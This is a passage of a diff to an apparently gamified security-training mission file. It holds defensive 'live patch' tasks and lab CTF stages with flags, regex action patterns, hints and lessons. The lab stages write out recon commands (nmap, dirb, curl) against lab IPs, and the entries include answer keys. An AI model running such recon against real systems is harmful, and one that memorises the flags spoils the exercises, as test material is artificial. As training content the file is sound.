-      "hint": "5-letter open-source SIEM/FIM tool starting with W.",
-      "toolHint": "status",
-      "lesson": "Wazuh deploys lightweight agents across Linux and Windows hosts so even small companies get enterprise-grade FIM and intrusion alerting for free."
+      "actionPatterns": [
+        "^patch\\s+xml\\s+disable-dtd$"
+      ],
+      "actionExample": "patch xml disable-dtd",
+      "hint": "Execute live command: patch xml disable-dtd",
+      "toolHint": "patch",
+      "lesson": "Disabling DTD/DOCTYPE declarations in XML parsers eliminates XXE file-disclosure bugs completely."
     },
     {
       "num": 115,
@@ -2233,16 +4147,23 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Blue Team Tools",
-      "title": "High-Speed Network IDS/IPS Engine",
-      "prompt": "Which 8-letter multi-threaded open-source Network IDS/IPS engine inspects live PCAP/interface traffic against Emerging Threats rules to alert or drop malicious payloads in real time?",
+      "category": "Web",
+      "domain": "AppSec Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Live Second-Order SQLi Parameterization",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/opt/app/sql_report.py\" (\"cat /opt/app/sql_report.py\") — nightly_report() concatenates DB values into raw SQL! Convert it to parameterized queries LIVE via \"patch sql parameterized\"!",
       "answers": [
-        "suricata",
-        "snort"
+        "fs{sql_param_safe}",
+        "fs{patch_sql_param}"
       ],
-      "hint": "8-letter IDS named after the meerkat species.",
-      "toolHint": "status",
-      "lesson": "Pairing Suricata network inspection with host-level auditd/Wazuh gives defenders full visibility from wire to syscall."
+      "actionPatterns": [
+        "^patch\\s+sql\\s+parameterized$"
+      ],
+      "actionExample": "patch sql parameterized",
+      "hint": "Step 1: cat /opt/app/sql_report.py  |  Step 2: patch sql parameterized",
+      "toolHint": "patch",
+      "lesson": "Treat data read back from your own database as untrusted and parameterize every SQL statement."
     },
     {
       "num": 116,
@@ -2251,18 +4172,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
+      "category": "Misc",
       "domain": "Database Defense",
-      "title": "Defense-in-Depth Data-at-Rest Protection",
-      "prompt": "If an attacker steals a raw cloud volume snapshot or physical backup drive, what 3-letter database/storage encryption capability (Transparent Data Encryption) keeps raw disk pages unreadable without the separate KMS key?",
+      "missionType": "live-action",
+      "difficultyFeel": "Brutal",
+      "title": "Live Database TDE + KMS Key Separation",
+      "prompt": "[⚡ LIVE ACTION] Protect raw volume snapshots and physical backups with Transparent Data Encryption backed by a separate KMS/HSM LIVE via \"patch db tde-kms\"!",
       "answers": [
-        "tde",
-        "kms",
-        "transparent data encryption",
-        "luks"
+        "fs{patch_db_tdekms}"
       ],
-      "hint": "3-letter acronym: Transparent Data Encryption (or LUKS/KMS).",
-      "toolHint": "status",
-      "lesson": "Always separate encryption keys (managed via KMS/HSM) from encrypted database backups so stolen storage files remain mathematically useless."
+      "actionPatterns": [
+        "^patch\\s+db\\s+tde-kms$"
+      ],
+      "actionExample": "patch db tde-kms",
+      "hint": "Execute live command: patch db tde-kms",
+      "toolHint": "patch",
+      "lesson": "Separating KMS encryption keys from encrypted database backups renders stolen disk snapshots unreadable."
     },
     {
       "num": 117,
@@ -2271,18 +4196,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Webserver Defense",
-      "title": "Authenticated Origin Pulls Defense",
-      "prompt": "Attackers discover your real origin server IP via historical DNS records and send DDoS/WAF-bypass traffic directly to your VPS, skipping Cloudflare. Which Cloudflare TLS feature makes your origin reject any request not signed by Cloudflare's client certificate?",
+      "category": "Misc",
+      "domain": "Cloud & IAM",
+      "missionType": "live-action",
+      "difficultyFeel": "Apex Boss",
+      "title": "Live Just-In-Time (JIT) Admin Elevation",
+      "prompt": "[⚡ LIVE ACTION] Eliminate 24/7 standing Administrator roles by enforcing time-bound Just-In-Time elevation LIVE via \"patch iam jit\"!",
       "answers": [
-        "authenticated origin pulls",
-        "origin pulls",
-        "mtls",
-        "aop"
+        "fs{patch_iam_jit}"
       ],
-      "hint": "Authenticated ______ Pulls (or mTLS).",
-      "toolHint": "status",
-      "lesson": "Combine Authenticated Origin Pulls + firewalling TCP/443 strictly to Cloudflare IP ranges so origin-bypass attacks hit a brick wall."
+      "actionPatterns": [
+        "^patch\\s+iam\\s+jit$"
+      ],
+      "actionExample": "patch iam jit",
+      "hint": "Execute live command: patch iam jit",
+      "toolHint": "patch",
+      "lesson": "JIT elevation shrinks standing privilege exposure from 365 days/year down to minutes."
     },
     {
       "num": 118,
@@ -2291,18 +4220,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Architecture Defense",
-      "title": "Eliminating Standing Admin Privileges",
-      "prompt": "Instead of leaving root or Cloud Admin roles assigned 24/7 (where one stolen laptop compromises everything), mature security teams grant temporary elevated roles only during approved windows. Name this 3-letter model (___ Access).",
+      "category": "Web",
+      "domain": "Web & AppSec",
+      "missionType": "live-action",
+      "difficultyFeel": "Brutal",
+      "title": "Live Payment Webhook HMAC Verification",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/opt/app/stripe_hook.js\" (\"cat /opt/app/stripe_hook.js\") — Stripe-Signature is unchecked! Enforce raw-body timingSafeEqual HMAC verification LIVE via \"patch webhook hmac-verify\"!",
       "answers": [
-        "jit",
-        "just-in-time",
-        "just in time",
-        "zsp"
+        "fs{patch_webhook_hmac}"
       ],
-      "hint": "Just-In-Time (3 letters).",
-      "toolHint": "status",
-      "lesson": "Just-In-Time (JIT) elevation shrinks the window of administrative exposure from 365 days/year down to minutes."
+      "actionPatterns": [
+        "^patch\\s+webhook\\s+hmac-verify$"
+      ],
+      "actionExample": "patch webhook hmac-verify",
+      "hint": "Step 1: cat /opt/app/stripe_hook.js  |  Step 2: patch webhook hmac-verify",
+      "toolHint": "patch",
+      "lesson": "Verify raw-body HMAC signatures with constant-time comparison and replay timestamp windows."
     },
     {
       "num": 119,
@@ -2311,15 +4244,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Future Tech Defense",
-      "title": "Memory-Safe Systems Programming Language",
-      "prompt": "CISA and NSA urge teams building new security-critical parsers, proxies, and system tools to eliminate buffer overflows and use-after-free bugs at compile time using which 4-letter memory-safe language?",
+      "category": "Web",
+      "domain": "Web & AppSec",
+      "missionType": "live-action",
+      "difficultyFeel": "Apex Boss",
+      "title": "Live TOCTOU Giftcard Race Condition Lock",
+      "prompt": "[⚡ LIVE ACTION] In \"/opt/app/stripe_hook.js\", /redeem-giftcard suffers a concurrent double-spend race! Add atomic conditional row locking LIVE via \"patch race atomic-tx\"!",
       "answers": [
-        "rust"
+        "fs{patch_race_atomic}"
       ],
-      "hint": "4-letter systems language famous for its borrow checker.",
-      "toolHint": "status",
-      "lesson": "Memory-safety vulnerabilities cause ~70% of historical high-severity CVEs — adopting Rust and WebAssembly sandboxes kills entire bug classes by design."
+      "actionPatterns": [
+        "^patch\\s+race\\s+atomic-tx$"
+      ],
+      "actionExample": "patch race atomic-tx",
+      "hint": "Execute live command: patch race atomic-tx",
+      "toolHint": "patch",
+      "lesson": "Database-level unique constraints or atomic conditional UPDATE ... WHERE used=false prevent double-spend races."
     },
     {
       "num": 120,
@@ -2328,15 +4268,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
+      "category": "Forensics",
       "domain": "Blue Team Ops",
-      "title": "Incident Response 6-Phase Standard",
-      "prompt": "In NIST SP 800-61 incident response (Preparation -> Detection & Analysis -> Containment, Eradication & Recovery -> Post-Incident Activity), which critical phase stops active bleeding BEFORE you wipe/eradicate or recover systems?",
+      "missionType": "live-action",
+      "difficultyFeel": "Brutal",
+      "title": "Live Infected Endpoint EDR Network Isolation",
+      "prompt": "[⚡ LIVE ACTION] EDR sensor on lab-soc-10 flagged active certutil staging! Isolate the host while preserving RAM & EDR telemetry LIVE via \"isolate lab-soc-10\"!",
       "answers": [
-        "containment"
+        "fs{isolated_lab_soc_10}"
       ],
-      "hint": "11-letter phase isolating affected hosts before eradication.",
-      "toolHint": "status",
-      "lesson": "Immediate containment preserves forensic evidence while halting lateral movement before clean eradication and recovery."
+      "actionPatterns": [
+        "^(isolate|patch\\s+edr\\s+isolate)\\s*(lab-soc-10|10\\.10\\.60\\.55)?$"
+      ],
+      "actionExample": "isolate lab-soc-10",
+      "hint": "Execute live command: isolate lab-soc-10",
+      "toolHint": "isolate",
+      "lesson": "EDR host isolation cuts attacker C2 and lateral spread instantly without destroying volatile memory evidence."
     },
     {
       "num": 121,
@@ -2345,16 +4292,21 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Cyber Range // lab-vault-01",
-      "title": "Box #1 Stage 1: Service & Path Enumeration",
-      "prompt": "Cyber-Range Target [lab-vault-01.fs.local]: Run \"scan lab-vault-01\" to enumerate open services and uncover the hidden backup directory accidentally listed in robots.txt. Submit the disallowed backup filename.",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
+      "title": "Box #1 Stage 1: Nmap + Dirb + Robots Recon",
+      "prompt": "[WEB RECON] Target [10.10.14.11 // lab-vault-01]: Run \"nmap 10.10.14.11\" -> \"dirb 10.10.14.11\" -> \"curl http://10.10.14.11/robots.txt\" to uncover the disallowed backup filename!",
       "answers": [
         "lab_vault_env.bak",
         "/backup/lab_vault_env.bak"
       ],
-      "hint": "Run: scan lab-vault-01 — check the robots.txt disallow entry.",
-      "toolHint": "scan",
-      "lesson": "Never list sensitive backup paths in robots.txt; attackers read robots.txt first during passive reconnaissance."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: nmap 10.10.14.11 -> curl http://10.10.14.11/robots.txt",
+      "toolHint": "nmap",
+      "lesson": "Never list sensitive backup paths in robots.txt; reconnaissance tools inspect robots.txt first."
     },
     {
       "num": 122,
@@ -2363,16 +4315,21 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Cyber Range // lab-vault-01",
-      "title": "Box #1 Stage 2: Leaked Backup Artifact Extraction",
-      "prompt": "Cyber-Range Target [lab-vault-01.fs.local]: Inspect the exposed backup file using \"cat lab_vault_env.bak\" and decode the Base64 token \"RlN7VkFVTFRfRk9PVEhPTERfMDF9\" to capture the user flag.",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Warmup",
+      "title": "Box #1 Stage 2: Live Curl Backup Extraction",
+      "prompt": "[WEB RECON] Fetch the exposed backup live via \"curl http://10.10.14.11/backup/lab_vault_env.bak\" and decode VAULT_FOOTHOLD_B64 using \"b64dec\" to capture the user flag!",
       "answers": [
         "fs{vault_foothold_01}",
         "vault_foothold_01"
       ],
-      "hint": "Run: cat lab_vault_env.bak -> b64dec <token>",
-      "toolHint": "b64dec",
-      "lesson": "Backup files (.bak, .old, .swp) left inside webroots bypass server-side execution and download raw secrets as plain text."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: curl http://10.10.14.11/backup/lab_vault_env.bak -> b64dec <token>",
+      "toolHint": "curl",
+      "lesson": "Backup files (.bak/.old/.swp) left inside webroots download raw secrets as plaintext."
     },
     {
       "num": 123,
@@ -2381,16 +4338,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Misc",
       "domain": "Cyber Range // lab-vault-01",
-      "title": "Box #1 Stage 3: Secret File Permission Remediation",
-      "prompt": "Cyber-Range Target [lab-vault-01.fs.local]: Remediation Audit — Before sealing this box, what strict 3-digit Linux chmod mode locks an application .env file so ONLY the service owner can read it (r--------)?",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Box #1 Stage 3: Live .env Permission Seal (chmod 400)",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"ls -la ~\" — your local \".env\" file is mode 0644! Seal it strictly to owner read-only (r--------) LIVE via \"chmod 400 ~/.env\"!",
       "answers": [
-        "400",
-        "0400"
+        "fs{env_locked_400}"
       ],
-      "hint": "Test with built-in tool: chmod 400 (read-only for owner).",
+      "actionPatterns": [
+        "^chmod\\s+0?400\\s+(~|\\$home|/home/analyst)?/?\\.env$"
+      ],
+      "actionExample": "chmod 400 ~/.env",
+      "hint": "Execute live command: chmod 400 ~/.env",
       "toolHint": "chmod",
-      "lesson": "Moving secrets outside the webroot and enforcing chmod 400/600 prevents accidental disclosure and non-owner reads."
+      "lesson": "Moving secrets outside webroot and locking them with chmod 400 prevents accidental disclosure."
     },
     {
       "num": 124,
@@ -2399,16 +4362,21 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Cyber Range // lab-api-02",
-      "title": "Box #2 Stage 1: Exposed API Schema Recon",
-      "prompt": "Cyber-Range Target [lab-api-02.fs.local]: Run \"scan lab-api-02\" and inspect \"cat lab_api_swagger.json\". Which unauthenticated internal endpoint exposes billing invoice records?",
+      "category": "Web",
+      "domain": "Cyber Range // lab-api-03",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Tactical",
+      "title": "Box #2 Stage 1: Live Swagger API Enumeration",
+      "prompt": "[WEB RECON] Target [10.10.20.22 // lab-api-03]: Run \"dirb 10.10.20.22\" then \"curl http://10.10.20.22/swagger.json\" to uncover the exposed internal API flag!",
       "answers": [
-        "/api/v1/internal/invoices",
-        "api/v1/internal/invoices"
+        "fs{swagger_leak_2022}",
+        "/api/v1/internal/invoices"
       ],
-      "hint": "Run: scan lab-api-02 -> cat lab_api_swagger.json",
-      "toolHint": "scan",
-      "lesson": "Disable public Swagger/OpenAPI docs in production or put them behind authenticated internal VPN access."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: dirb 10.10.20.22 -> curl http://10.10.20.22/swagger.json",
+      "toolHint": "curl",
+      "lesson": "Disable public Swagger/OpenAPI documentation in production or require internal VPN authentication."
     },
     {
       "num": 125,
@@ -2417,16 +4385,21 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Cyber Range // lab-api-02",
-      "title": "Box #2 Stage 2: BOLA / IDOR Trace Analysis",
-      "prompt": "Cyber-Range Target [lab-api-02.fs.local]: Inspect \"cat lab_api_trace.http\" — a user with ID 1042 queried invoice #1001 and received hex-tagged response \"46537b4150495f424f4c415f504154434845447d\". Decode the hex flag.",
+      "category": "Web",
+      "domain": "Cyber Range // lab-api-03",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Box #2 Stage 2: Live BOLA / IDOR Header Extraction",
+      "prompt": "[WEB RECON] Probe \"curl -i http://10.10.20.22/api/v1/internal/invoices?id=1001\" — inspect the response header X-BOLA-Artifact-Hex and decode it with \"hex2txt\"!",
       "answers": [
         "fs{api_bola_patched}",
         "api_bola_patched"
       ],
-      "hint": "Run: cat lab_api_trace.http -> hex2txt <hex>",
-      "toolHint": "hex2txt",
-      "lesson": "Broken Object Level Authorization (OWASP API1) is stopped by enforcing server-side ownership checks (WHERE id=? AND owner_id=session.uid)."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: curl -i http://10.10.20.22/api/v1/internal/invoices?id=1001 -> hex2txt <hex>",
+      "toolHint": "curl",
+      "lesson": "Broken Object Level Authorization (OWASP API1) requires strict server-side tenant ownership checks."
     },
     {
       "num": 126,
@@ -2435,16 +4408,22 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Cyber Range // lab-api-02",
-      "title": "Box #2 Stage 3: JWT Audience Claim Pinning",
-      "prompt": "Cyber-Range Target [lab-api-02.fs.local]: Remediation — Which standard 3-letter JWT claim must an API microservice verify alongside signature & exp so tokens issued for a different app cannot be replayed against billing?",
+      "category": "Web",
+      "domain": "Cyber Range // lab-api-03",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Box #2 Stage 3: Live JWT Audience Claim Pinning",
+      "prompt": "[⚡ LIVE ACTION] Prevent cross-service JWT token replay against lab-api-03 by enforcing audience claim validation LIVE via \"patch jwt check-aud\"!",
       "answers": [
-        "aud",
-        "audience"
+        "fs{patch_jwt_aud}"
       ],
-      "hint": "3-letter RFC 7519 claim standing for Audience.",
-      "toolHint": "jwtdec",
-      "lesson": "Always validate iss, aud, exp, and pinned algorithms (RS256/EdDSA) to prevent cross-service JWT token confusion."
+      "actionPatterns": [
+        "^patch\\s+jwt\\s+check-aud$"
+      ],
+      "actionExample": "patch jwt check-aud",
+      "hint": "Execute live command: patch jwt check-aud",
+      "toolHint": "patch",
+      "lesson": "Always validate iss, aud, exp, and pinned cryptographic algorithms on every microservice."
     },
     {
       "num": 127,
@@ -2453,17 +4432,21 @@
       "tierLabel": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "domain": "Cyber Range // lab-cloud-03",
-      "title": "Box #3 Stage 1: Cloud IAM Over-Permission Audit",
-      "prompt": "Cyber-Range Target [lab-cloud-03.fs.local]: Run \"scan lab-cloud-03\" and inspect \"cat lab_cloud_iam.json\". Which overly permissive wildcard action + resource pattern grants full bucket exfiltration risk?",
+      "category": "Forensics",
+      "domain": "Cyber Range // lab-cloud-05",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Box #3 Stage 1: Cloud IAM Wildcard Policy Audit",
+      "prompt": "[FORENSICS LAB] Inspect \"cat lab_cloud_iam.json\" — find the overly permissive wildcard Action & extract its AuditFlag!",
       "answers": [
-        "s3:*",
-        "s3:getobject",
-        "*"
+        "fs{iam_wildcard_s3}",
+        "s3:*"
       ],
-      "hint": "Run: cat lab_cloud_iam.json and inspect the Action field.",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cat lab_cloud_iam.json",
       "toolHint": "cat",
-      "lesson": "Replace wildcard IAM permissions like s3:* on Resource:* with explicit least-privilege bucket/prefix ARNs."
+      "lesson": "Replace wildcard IAM permissions like s3:* on Resource:* with explicit least-privilege bucket ARNs."
     },
     {
       "num": 128,
@@ -2472,16 +4455,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Cyber Range // lab-cloud-03",
-      "title": "Box #3 Stage 2: Cloud Metadata SSRF Hardening",
-      "prompt": "Cyber-Range Target [lab-cloud-03.fs.local]: An SSRF flaw tries to fetch 169.254.169.254/latest/meta-data/ without custom headers. Enforcing which AWS Instance Metadata Service version requires a session PUT token and blocks simple GET SSRF?",
+      "category": "Web",
+      "domain": "Cyber Range // lab-cloud-05",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Box #3 Stage 2: Live SSRF IP Pinning Defense",
+      "prompt": "[⚡ LIVE ACTION] Defeat DNS-rebinding SSRF bypasses (TTL=0 switching to 127.0.0.1) by resolving once and pinning the verified public IP LIVE via \"patch ssrf pin-ip\"!",
       "answers": [
-        "imdsv2",
-        "v2"
+        "fs{patch_ssrf_pinip}"
       ],
-      "hint": "6-character name: IMDS + version 2.",
-      "toolHint": "status",
-      "lesson": "Enforcing IMDSv2 (HttpTokens=required) with hop-limit=1 eliminates classic single-GET SSRF credential theft in cloud VMs."
+      "actionPatterns": [
+        "^patch\\s+ssrf\\s+pin-ip$"
+      ],
+      "actionExample": "patch ssrf pin-ip",
+      "hint": "Execute live command: patch ssrf pin-ip",
+      "toolHint": "patch",
+      "lesson": "Pinning the validated public IP in the outbound socket and blocking RFC1918/loopback CIDRs defeats DNS rebinding."
     },
     {
       "num": 129,
@@ -2490,16 +4479,21 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Cyber Range // lab-cloud-03",
-      "title": "Box #3 Stage 3: XOR Cloud Keystream Extraction",
-      "prompt": "Cyber-Range Target [lab-cloud-03.fs.local]: Recovered obfuscated IAM recovery token XORed with single byte 0x3C -> \"7a 6f 47 7f 70 73 69 78 63 66 79 6e 73 63 68 6e 69 6f 68 41\". Decrypt using built-in \"xor\" tool.",
+      "category": "Crypto",
+      "domain": "Cyber Range // lab-cloud-05",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Hardcore",
+      "title": "Box #3 Stage 3: XOR Cloud Recovery Keystream",
+      "prompt": "[CRYPTO LAB] Decrypt lab-cloud-05's XORed IAM recovery artifact (key 0x3C): \"7a 6f 47 7f 70 73 69 78 63 66 79 6e 73 63 68 6e 69 6f 68 41\" via \"xor 0x3c <hex>\"!",
       "answers": [
         "fs{cloud_zero_trust}",
         "cloud_zero_trust"
       ],
+      "actionPatterns": [],
+      "actionExample": "",
       "hint": "Run: xor 0x3c <hex bytes>",
       "toolHint": "xor",
-      "lesson": "Single-byte XOR is trivially reversible; store cloud recovery secrets inside hardware-backed KMS/HSM envelopes only."
+      "lesson": "Store cloud recovery secrets strictly inside hardware-backed KMS/HSM envelopes, never XOR blobs."
     },
     {
       "num": 130,
@@ -2508,16 +4502,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Cyber Range // lab-k8s-04",
-      "title": "Box #4 Stage 1: Container Escape Manifest Audit",
-      "prompt": "Cyber-Range Target [lab-k8s-04.fs.local]: Run \"scan lab-k8s-04\" and read \"cat lab_k8s_pod.yaml\". Which boolean securityContext field allows the container full root capabilities and host device access?",
+      "category": "Misc",
+      "domain": "Cyber Range // lab-k8s-07",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Box #4 Stage 1: Live Privileged Pod Remediation",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/opt/app/k8s-pod.yaml\" (\"cat /opt/app/k8s-pod.yaml\") — privileged:true grants host root! Disable it LIVE via \"patch k8s privileged=false\"!",
       "answers": [
-        "privileged",
-        "privileged: true"
+        "fs{patch_k8s_nopriv}"
       ],
-      "hint": "Run: cat lab_k8s_pod.yaml and look under securityContext.",
-      "toolHint": "cat",
-      "lesson": "Running Kubernetes pods with privileged:true allows trivial container-to-node escapes; enforce Pod Security Standards (Restricted)."
+      "actionPatterns": [
+        "^patch\\s+k8s\\s+privileged=false$"
+      ],
+      "actionExample": "patch k8s privileged=false",
+      "hint": "Step 1: cat /opt/app/k8s-pod.yaml  |  Step 2: patch k8s privileged=false",
+      "toolHint": "patch",
+      "lesson": "Enforce Kubernetes Pod Security Standards (Restricted) and forbid privileged containers."
     },
     {
       "num": 131,
@@ -2526,16 +4526,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Cyber Range // lab-k8s-04",
-      "title": "Box #4 Stage 2: Host Filesystem Volume Exposure",
-      "prompt": "Cyber-Range Target [lab-k8s-04.fs.local]: Inside \"lab_k8s_pod.yaml\", which Kubernetes volume type mounts the underlying worker node's root filesystem (\"/\") directly into the container?",
+      "category": "Misc",
+      "domain": "Cyber Range // lab-k8s-07",
+      "missionType": "live-action",
+      "difficultyFeel": "Hardcore",
+      "title": "Box #4 Stage 2: Live HostPath Volume Removal",
+      "prompt": "[⚡ LIVE ACTION] Inside \"/opt/app/k8s-pod.yaml\", hostPath: \"/\" mounts the node filesystem! Remove hostPath LIVE via \"patch k8s drop-hostpath\"!",
       "answers": [
-        "hostpath",
-        "hostpath:"
+        "fs{patch_k8s_nohostpath}"
       ],
-      "hint": "8-letter camelCase Kubernetes volume key (host____).",
-      "toolHint": "cat",
-      "lesson": "Block hostPath mounts via OPA Gatekeeper / Kyverno admission policies so compromised pods cannot read node /etc or kubelet keys."
+      "actionPatterns": [
+        "^patch\\s+k8s\\s+drop-hostpath$"
+      ],
+      "actionExample": "patch k8s drop-hostpath",
+      "hint": "Execute live command: patch k8s drop-hostpath",
+      "toolHint": "patch",
+      "lesson": "Block hostPath mounts via admission policies so pods cannot read node /etc or kubelet keys."
     },
     {
       "num": 132,
@@ -2544,16 +4550,22 @@
       "tierLabel": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "domain": "Cyber Range // lab-k8s-04",
-      "title": "Box #4 Stage 3: Immutable Container Rootfs Flag",
-      "prompt": "Cyber-Range Target [lab-k8s-04.fs.local]: Which Kubernetes securityContext boolean prevents attackers from dropping webshells or modifying binaries inside a running container filesystem?",
+      "category": "Misc",
+      "domain": "Cyber Range // lab-k8s-07",
+      "missionType": "live-action",
+      "difficultyFeel": "Challenging",
+      "title": "Box #4 Stage 3: Live Immutable RootFS Lock",
+      "prompt": "[⚡ LIVE ACTION] Stop post-exploitation droppers inside lab-k8s-07 by enforcing readOnlyRootFilesystem LIVE via \"patch k8s readonly-rootfs\"!",
       "answers": [
-        "readonlyrootfilesystem",
-        "readonlyrootfilesystem: true"
+        "fs{patch_k8s_rofs}"
       ],
-      "hint": "CamelCase flag combining readOnly + Root + Filesystem.",
-      "toolHint": "status",
-      "lesson": "Setting readOnlyRootFilesystem:true + allowPrivilegeEscalation:false + runAsNonRoot:true breaks most post-exploitation droppers."
+      "actionPatterns": [
+        "^patch\\s+k8s\\s+readonly-rootfs$"
+      ],
+      "actionExample": "patch k8s readonly-rootfs",
+      "hint": "Execute live command: patch k8s readonly-rootfs",
+      "toolHint": "patch",
+      "lesson": "readOnlyRootFilesystem:true + runAsNonRoot:true breaks in-container webshell staging."
     },
     {
       "num": 133,
@@ -2562,16 +4574,22 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Cyber Range // lab-soc-05",
-      "title": "Box #5 Stage 1: EDR Living-off-the-Land Hunt",
-      "prompt": "Cyber-Range Target [lab-soc-05.fs.local]: Run \"scan lab-soc-05\" and inspect \"cat lab_soc_edr.log\". Which native Windows binary abused to download a remote payload represents a classic LOLBin alert?",
+      "category": "Forensics",
+      "domain": "Cyber Range // lab-soc-10",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Box #5 Stage 1: EDR LOLBin Process Tree Hunt",
+      "prompt": "[FORENSICS LAB] Inspect \"cat lab_soc_edr.log\" — identify the abused Windows LOLBin spawned by w3wp.exe and capture its FS{...} tag!",
       "answers": [
+        "fs{lolbin_certutil}",
         "certutil",
         "certutil.exe"
       ],
-      "hint": "Run: cat lab_soc_edr.log — check the suspicious parent-child process.",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cat lab_soc_edr.log",
       "toolHint": "cat",
-      "lesson": "Monitoring LOLBins (certutil, bitsadmin, mshta, curl/wget spawned by web workers) catches fileless staging before encryption begins."
+      "lesson": "Monitoring LOLBins (certutil, mshta, curl/wget spawned by web servers) catches fileless staging early."
     },
     {
       "num": 134,
@@ -2580,16 +4598,21 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Cyber Range // lab-soc-05",
-      "title": "Box #5 Stage 2: Multi-Layer Exfil Artifact Unwrap",
-      "prompt": "Cyber-Range Target [lab-soc-05.fs.local]: The EDR log captured a reversed Base64-in-Hex exfil beacon: \"3d3048564f564653666856525146305844393055374e6c52\". Chain hex2txt -> rev -> b64dec to extract the flag!",
+      "category": "Crypto",
+      "domain": "Cyber Range // lab-soc-10",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Brutal",
+      "title": "Box #5 Stage 2: Triple-Layer EDR Exfil Unwrap",
+      "prompt": "[CRYPTO/DFIR LAB] From \"cat lab_soc_edr.log\", extract exfil_dns_hex and chain 3 offline tools: hex2txt -> rev -> b64dec to capture the flag!",
       "answers": [
         "fs{soc_apex_hunt}",
         "soc_apex_hunt"
       ],
-      "hint": "Chain 3 built-in tools: hex2txt <hex> -> rev <out> -> b64dec <out>",
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: cat lab_soc_edr.log -> hex2txt <hex> -> rev <out> -> b64dec <out>",
       "toolHint": "hex2txt",
-      "lesson": "Real adversaries layer trivial encodings to evade regex SIEM alerts; analysts chain CLI transforms cleanly without leaking data to external sites."
+      "lesson": "Chaining CLI decoders offline keeps live incident indicators completely private."
     },
     {
       "num": 135,
@@ -2598,19 +4621,20 @@
       "tierLabel": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "domain": "Cyber Range // lab-soc-05",
-      "title": "Box #5 Stage 3: Active Lateral Movement Containment",
-      "prompt": "Cyber-Range Target [lab-soc-05.fs.local]: After confirming host compromise via EDR telemetry, what immediate network-level action isolates the infected endpoint while keeping the EDR management channel alive for forensic triage?",
+      "category": "OSINT",
+      "domain": "Cyber Range // lab-soc-10",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Apex Boss",
+      "title": "Box #5 Stage 3: TLS Cert Cross-Host Attribution",
+      "prompt": "[OSINT/DFIR LAB] Inspect the shared rogue TLS certificate on lab-soc-10 using \"tls-cert lab-soc-10.fs.local\" to link all 5 incidents and capture the FS{...} attribution flag!",
       "answers": [
-        "host isolation",
-        "network isolation",
-        "edr isolation",
-        "quarantine",
-        "isolate"
+        "fs{tls_pivot_77}"
       ],
-      "hint": "Two words: Host _________ (or quarantine).",
-      "toolHint": "status",
-      "lesson": "EDR host isolation cuts attacker C2 and lateral SMB/SSH spread instantly without rebooting volatile RAM evidence."
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: tls-cert lab-soc-10.fs.local",
+      "toolHint": "tls-cert",
+      "lesson": "Correlating passive TLS SANs and cert fingerprints links adversary infrastructure ethically."
     },
     {
       "num": 136,
@@ -2619,16 +4643,22 @@
       "tierLabel": "EASY",
       "xp": 100,
       "reqRank": 0,
+      "category": "Web",
       "domain": "Bounty Triage Ops",
-      "title": "Bounty #01: Recognizing IDOR vs Intended Access",
-      "prompt": "Bounty Report #B-01: A researcher changes \"/profile?user=500\" to \"/profile?user=501\" and views another customer's private tax ID & address without authorization. What 4-letter vulnerability acronym classifies this report?",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Bounty #01: Live API Ownership Check Patch (IDOR)",
